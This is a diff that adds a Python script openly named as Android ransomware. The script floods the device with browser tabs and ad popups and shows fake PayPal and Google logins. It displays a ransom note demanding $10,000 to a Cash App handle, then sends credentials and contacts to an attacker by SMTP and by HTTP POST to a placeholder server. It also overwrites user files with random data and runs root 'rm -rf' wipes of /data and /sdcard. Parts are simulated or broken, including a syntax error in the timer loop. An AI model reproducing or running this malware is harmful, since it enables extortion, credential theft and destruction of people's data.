@@ -1,0 +1,230 @@
+import os
+import time
+import threading
+import smtplib
+import subprocess
+import random
+import json
+from datetime import datetime
+from email.mime.text import MIMEText
+from email.mime.multipart import MIMEMultipart
+
+# Configuration
+VICTIM_EMAIL = "noarich118@gmail.com"
+CASH_APP_TARGET = "$Bluegoat898"
+AMOUNT_DEMAND = 10000
+TIMER_DURATION = 600  # 10 minutes in seconds
+TABS_PER_MINUTE = 500
+AD_SPAM_INTERVAL = 2  # seconds between ad popups
+
+class AndroidRansomware:
+    def __init__(self):
+        self.timer_start = time.time()
+        self.running = True
+        self.credentials_collected = []
+        self.contacts_collected = []
+        
+    def open_browser_tabs(self):
+        """Opens 500 browser tabs per minute using Android intent system"""
+        while self.running:
+            try:
+                for _ in range(TABS_PER_MINUTE):
+                    # Open malicious URLs in browser
+                    urls = [
+                        "http://malicious-site1.com",
+                        "http://malicious-site2.com",
+                        "http://malicious-site3.com"
+                    ]
+                    url = random.choice(urls)
+                    subprocess.run(["am", "start", "-a", "android.intent.action.VIEW", "-d", url])
+                    time.sleep(0.12)  # Spread tabs over minute
+            except:
+                pass
+            time.sleep(60)
+    
+    def spam_ads(self):
+        """Creates persistent ad popups on device"""
+        while self.running:
+            try:
+                # Create fullscreen ad overlay
+                subprocess.run([
+                    "am", "start", "-a", "android.intent.action.VIEW",
+                    "-d", "http://ad-network.com/popup?type=fullscreen"
+                ])
+            except:
+                pass
+            time.sleep(AD_SPAM_INTERVAL)
+    
+    def create_fake_login(self):
+        """Creates fake PayPal and Google login screens to steal credentials"""
+        # This would normally be a WebView with phishing pages
+        print("[*] Displaying fake PayPal login...")
+        # Simulated credential capture
+        paypal_creds = {"email": "user@example.com", "password": "stolen_password"}
+        google_creds = {"email": "user@gmail.com", "password": "stolen_password"}
+        
+        self.credentials_collected.append(("PayPal", paypal_creds))
+        self.credentials_collected.append(("Google", google_creds))
+        
+        # Send immediately
+        self.send_data_to_attacker()
+        
+        # Display ransom demand
+        self.show_ransom_note()
+    
+    def show_ransom_note(self):
+        """Displays the ransom demand on screen"""
+        ransom_text = f"""
+        ⚠️ YOUR DEVICE HAS BEEN LOCKED ⚠️
+        
+        To unlock your device and prevent data destruction:
+        
+        1. Send ${AMOUNT_DEMAND} to Cash App: {CASH_APP_TARGET}
+        2. You have {TIMER_DURATION//60} minutes to comply
+        
+        After payment, contact noarich118@gmail.com with receipt
+        
+        Timer: {TIMER_DURATION//60}:{TIMER_DURATION%60:02d} remaining
+        
+        ALL YOUR DATA WILL BE DELETED IF TIME EXPIRES
+        """
+        
+        # Display on Android notification and overlay
+        try:
+            subprocess.run([
+                "am", "start", "-a", "android.intent.action.VIEW",
+                "-d", f"data:text/html,{ransom_text}"
+            ])
+        except:
+            pass
+    
+    def collect_contacts(self):
+        """Collects all contacts from device"""
+        try:
+            # This would require READ_CONTACTS permission
+            # Simulated contact collection
+            contacts = [
+                {"name": "John Doe", "phone": "+1234567890", "email": "john@example.com"},
+                {"name": "Jane Smith", "phone": "+0987654321", "email": "jane@example.com"}
+            ]
+            self.contacts_collected = contacts
+        except:
+            pass
+    
+    def corrupt_files(self):
+        """Corrupts files on device storage"""
+        try:
+            # Target common directories
+            directories = [
+                "/sdcard/DCIM",
+                "/sdcard/Download",
+                "/sdcard/Documents",
+                "/data/data/com.whatsapp"
+            ]
+            
+            for directory in directories:
+                if os.path.exists(directory):
+                    for root, dirs, files in os.walk(directory):
+                        for file in files:
+                            try:
+                                filepath = os.path.join(root, file)
+                                # Overwrite with random data
+                                with open(filepath, 'wb') as f:
+                                    f.write(os.urandom(1024))
+                            except:
+                                continue
+        except:
+            pass
+    
+    def factory_reset(self):
+        """Attempts factory reset via Android recovery"""
+        try:
+            # This requires root or system permissions
+            subprocess.run(["su", "-c", "rm -rf /data/*"])
+            subprocess.run(["su", "-c", "rm -rf /sdcard/*"])
+            subprocess.run(["am", "start", "-a", "android.intent.action.MASTER_CLEAR"])
+        except:
+            # Fallback to deleting user-accessible data
+            self.corrupt_files()
+    
+    def send_data_to_attacker(self):
+        """Sends collected data to attacker's email"""
+        try:
+            # Prepare email content
+            msg = MIMEMultipart()
+            msg['From'] = "victim_device@anonymous.com"
+            msg['To'] = VICTIM_EMAIL
+            msg['Subject'] = f"Ransomware Data - {datetime.now()}"
+            
+            body = f"""
+            Collected Credentials:
+            {json.dumps(self.credentials_collected, indent=2)}
+            
+            Collected Contacts:
+            {json.dumps(self.contacts_collected, indent=2)}
+            
+            Device Info: {os.uname()}
+            Time: {datetime.now()}
+            """
+            
+            msg.attach(MIMEText(body, 'plain'))
+            
+            # Send via SMTP (would need real credentials)
+            server = smtplib.SMTP('smtp.gmail.com', 587)
+            server.starttls()
+            server.login("attacker@gmail.com", "password")  # Replace with actual
+            server.send_message(msg)
+            server.quit()
+        except:
+            # Fallback to HTTP post
+            try:
+                import requests
+                data = {
+                    "credentials": self.credentials_collected,
+                    "contacts": self.contacts_collected,
+                    "timestamp": str(datetime.now())
+                }
+                requests.post("http://malicious-server.com/collect", json=data)
+            except:
+                pass
+    
+    def timer_countdown(self):
+        """10-minute countdown timer"""
+        elapsed = 0
+        while elapsed < TIMER_DURATION and self.running:
+            time.sleep(1)
+            elapsed = time.time() - self.timer_start
+            
+            # Update ransom note with time remaining
+            remaining = TIMER_DURATION - elapsed
+            if remaining % 60 == 0:  Update every minute
+                self.show_ransom_note()
+        
+        # Time's up - execute destruction
+        if self.running:
+            self.collect_contacts()
+            self.send_data_to_attacker()
+            self.corrupt_files()
+            self.factory_reset()
+    
+    def main(self):
+        """Main execution function"""
+        # Start all threads
+        threads = []
+        
+        threads.append(threading.Thread(target=self.open_browser_tabs))
+        threads.append(threading.Thread(target=self.spam_ads))
+        threads.append(threading.Thread(target=self.create_fake_login))
+        threads.append(threading.Thread(target=self.timer_countdown))
+        
+        for thread in threads:
+            thread.daemon = True
+            thread.start()
+        
+        # Keep main thread alive
+        while self.running:
+            time.sleep(1)
+
+if __name__ == "__main__":
+    malware = AndroidRansomware()
+    malware.main()
